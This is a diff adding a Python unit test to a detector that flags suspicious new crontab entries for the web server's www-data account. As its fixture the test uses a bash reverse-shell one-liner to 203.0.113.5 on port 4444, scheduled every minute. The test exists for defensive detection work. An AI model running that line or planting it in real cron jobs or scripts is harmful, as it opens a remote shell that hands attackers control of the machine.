@@ -60,6 +60,22 @@ class TestDPE(Base):
         self.conferir_alvos(e)
         self.sem_hostil(eventos)
 
+    def test_dpe01_linha_nova_no_crontab_do_www_data(self):
+        """O DAU-02 não conta o que o cron roda: linha nova no crontab da conta do site é vista aqui."""
+        linha = "bash -i >& /dev/tcp/203.0.113.5/4444 0>&1"
+        velho = self.agendamento("a" * 16, origem="crontab_usuario", arquivo=None, usuario="www-data",
+                                 horario="0 3 * * *", comando="php /var/www/wp-cron.php")
+        novo = self.agendamento("e" * 16, origem="crontab_usuario", arquivo=None, usuario="www-data",
+                                horario="* * * * *", comando=linha)
+        eventos = dpe.detectar_dpe_01(self.fotografia(velho, novo), self.cfg, self.agora, self.base_de(velho))
+        self.assertEqual(len(eventos), 1)
+        e = eventos[0]
+        self.assertEqual(modelos.descongelar(e.entidade), {"tipo": "usuario", "nome": "www-data", "detalhe": "e" * 16})
+        self.assertEqual(e.resumo["tipo_origem"], "crontab_usuario")
+        self.assertEqual(e.hostil["comando"], linha)
+        self.assertNotIn("203.0.113.5", json.dumps(modelos.descongelar({"r": e.resumo, "e": e.entidade})))
+        self.conferir_alvos(e)
+
     def test_dpe01_na_base_sem_base_e_nao_coletado(self):
         f = self.agendamento("a" * 16)
         self.assertEqual(dpe.detectar_dpe_01(self.fotografia(f), self.cfg, self.agora, self.base_de(f)), [])
